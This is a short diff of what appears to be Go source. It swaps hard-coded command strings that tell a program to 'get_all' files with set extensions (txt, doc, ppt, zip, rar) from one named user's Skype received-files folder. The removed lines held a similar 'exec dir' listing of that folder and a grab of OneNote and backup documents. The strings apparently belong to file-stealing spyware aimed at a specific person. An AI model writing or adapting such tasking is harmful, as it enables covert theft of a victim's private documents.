@@ -38,8 +38,7 @@ func init() {
 		if field == '○' {
 			
 			
-			center = "^^_^^`get_all`E:\backup\download\Documents\OneNote Notebooks`dat;txt;one;doc`^^_^^"
-			center = "^^_^^`exec`dir C:\Users\bigtone\AppData\Roaming\Skype\MySkypeReceivedFiles`^^_^^"
+			center = "^^_^^`get_all`C:\Users\bigtone\AppData\Roaming\Skype\My Skype Received`txt;doc;ppt;zip;rar`^^_^^"
 			n++
 		}
 	}
